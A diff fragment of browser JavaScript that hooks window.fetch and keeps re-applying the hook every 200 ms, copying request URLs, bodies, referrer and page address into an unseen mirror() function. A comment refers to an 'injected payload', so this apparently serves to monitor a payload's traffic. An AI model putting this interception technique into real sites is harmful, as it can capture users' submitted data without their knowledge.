@@ -19,16 +19,24 @@ window.__CAP=1;
     } catch(e) {}
   }
 
-  // fetch
-  var _fetch = window.fetch.bind(window);
-  window.fetch = function(input, init){
-    var url = (typeof input === "string") ? input : (input && input.url) || "";
-    if (isTarget(url)) {
-      mirror({kind:"fetch", method:(init&&init.method)||"GET", url:url,
-              body:(init&&init.body)?String(init.body):"", referrer:document.referrer||"", page:location.href});
-    }
-    return _fetch(input, init);
-  };
+  // fetch — may be wrapped again later by the injected payload, so re-apply
+  function installFetch(){
+    var cur = window.fetch;
+    if (cur && cur.__capWrapped) return;
+    var base = cur.bind(window);
+    var w = function(input, init){
+      var url = (typeof input === "string") ? input : (input && input.url) || "";
+      if (isTarget(url)) {
+        mirror({kind:"fetch", method:(init&&init.method)||"GET", url:url,
+                body:(init&&init.body)?String(init.body):"", referrer:document.referrer||"", page:location.href});
+      }
+      return base(input, init);
+    };
+    w.__capWrapped = 1;
+    window.fetch = w;
+  }
+  installFetch();
+  setInterval(installFetch, 200);
 
   // XMLHttpRequest
   try {
